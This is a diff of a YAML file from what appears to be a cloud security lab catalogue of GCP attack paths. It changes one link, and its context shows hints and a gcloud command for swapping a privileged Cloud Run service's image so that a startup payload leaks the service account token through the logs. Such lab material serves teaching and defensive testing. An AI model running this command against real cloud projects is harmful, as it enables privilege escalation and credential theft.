@@ -78,7 +78,7 @@ attackMap:
       hints:
         - "You cannot create a new service here, but you can UPDATE an existing one. Enumerate Cloud Run services (run.services.list), find one running as a privileged service account, and swap its image. Cloud Run enforces iam.serviceAccounts.actAs on the service's CURRENT runtime SA for any update -- even an image-only change -- so you need actAs on that SA."
         - "A public Docker Hub image (docker.io/library/python:3.13-slim) with a command override needs no registry permissions -- Cloud Run's service agent pulls it server-side. The update creates a new revision whose container starts for the health check; your startup payload exfiltrates before you ever invoke it."
-        - "Container stdout is block-buffered -- flush your print calls or the token never reaches Cloud Logging. Read it back from the Cloud Run revision logs. See https://pathfinding.cloud/paths/gcp-cloudrunserviceimages-002 for details."
+        - "Container stdout is block-buffered -- flush your print calls or the token never reaches Cloud Logging. Read it back from the Cloud Run revision logs. See https://pathfinding.cloud/paths/gcp/gcp-cloudrunserviceimages-002 for details."
       commands:
         - description: "Update the existing victim service, swapping its image for a public Docker Hub image running the exfil payload"
           command: "gcloud run services update pl-cri002-victim-{resource_suffix} --image=docker.io/library/python:3.13-slim --region={region} --project={project_id} --command=python --args=-c --args='import os;exec(os.environ[\"EXFIL_PAYLOAD\"])' --env-vars-file=<payload.yaml> --impersonate-service-account=pl-prod-cri002-start@{project_id}.iam.gserviceaccount.com"
